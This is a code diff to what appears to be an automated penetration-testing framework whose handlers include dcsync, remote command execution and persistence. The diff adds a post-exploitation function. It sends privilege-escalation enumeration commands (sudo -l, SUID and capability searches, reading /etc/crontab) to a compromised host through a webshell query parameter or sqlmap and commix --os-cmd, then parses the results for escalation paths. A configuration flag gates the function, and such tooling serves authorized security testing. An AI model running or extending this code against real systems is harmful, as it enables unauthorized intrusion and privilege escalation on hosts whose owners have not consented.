@@ -42,6 +42,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "dcsync": dcsync,
         "rce_command": rce_command,
         "post_recon": post_recon,
+        "local_privesc_check": local_privesc_check,
         "persistence": _persistence,
     }.get(intent.type)
     if handler is None:
@@ -551,6 +552,52 @@ def post_recon(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     result.summary = f"post-exploitation enumeration on {host} via {vector}: {len(users)} user(s)"
     result.sensitive = True
     result.artifacts = {"host": host, "vector": vector, "users": len(users)}
+    return result
+
+
+PRIVESC_COMMANDS = ("id; uname -a; sudo -l 2>/dev/null; "
+                    "find / -perm -4000 -type f 2>/dev/null; "
+                    "getcap -r / 2>/dev/null; cat /etc/crontab 2>/dev/null")
+
+
+def local_privesc_check(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_post_exploitation:
+        return ToolOutcome(status="failed", summary="post-exploitation is disabled by configuration",
+                           error="offensive.allow_post_exploitation is false", limitations=["no privesc check ran"])
+    vector = intent.payload.get("vector")
+    url = intent.target
+    host = urlparse(url).hostname or url
+    out = ctx.artifact_dir(intent)
+    if vector == "webshell":
+        cmd = Command(label="local_privesc_check", tool="curl",
+                      argv=["-sS", "-k", "--max-time", "60", f"{url}?cmd={quote(PRIVESC_COMMANDS, safe='')}"],
+                      targets=[host], timeout=ctx.app.config.offensive.timeouts.get("local_privesc_check", 120))
+    elif vector == "sqlmap":
+        cmd = Command(label="local_privesc_check", tool="sqlmap",
+                      argv=["-u", url, "--batch", "--os-cmd", PRIVESC_COMMANDS, "--output-dir", str(out / "sqlmap")],
+                      targets=[host], timeout=ctx.app.config.offensive.timeouts.get("local_privesc_check", 900))
+    elif vector == "commix":
+        cmd = Command(label="local_privesc_check", tool="commix",
+                      argv=["--url", url, "--batch", "--os-cmd", PRIVESC_COMMANDS, "--output-dir", str(out / "commix")],
+                      targets=[host], timeout=ctx.app.config.offensive.timeouts.get("local_privesc_check", 900))
+    else:
+        raise IntentError(f"unsupported local_privesc_check vector {vector!r}")
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    suid = re.findall(r"(?m)^(/[\w./+-]+)$", text)
+    caps = re.findall(r"(?m)^(/[\w./+-]+)\s+(cap_\w+.*)$", text)
+    sudo_all = bool(re.search(r"NOPASSWD|may run|\(ALL", text))
+    kernel = next((ln for ln in text.splitlines() if "Linux" in ln or "GNU" in ln), "")
+    value = {"host": host, "vector": vector, "suid": suid[:100], "capabilities": caps[:50],
+             "sudo": sudo_all, "kernel": kernel[:200], "evidence": _clip(text, 8000)}
+    result.facts.append(IntentFact("privesc.candidates", value, "local_privesc_check"))
+    result.assets.append(AssetCandidate("privesc", f"privesc:{host}", value, sensitive=True))
+    result.summary = (f"local privesc check on {host}: {len(suid)} SUID, "
+                      f"{len(caps)} capability(s), sudo={'yes' if sudo_all else 'no'}")
+    result.sensitive = True
+    result.artifacts = {"host": host, "suid": len(suid), "capabilities": len(caps), "sudo": sudo_all}
     return result
 
 
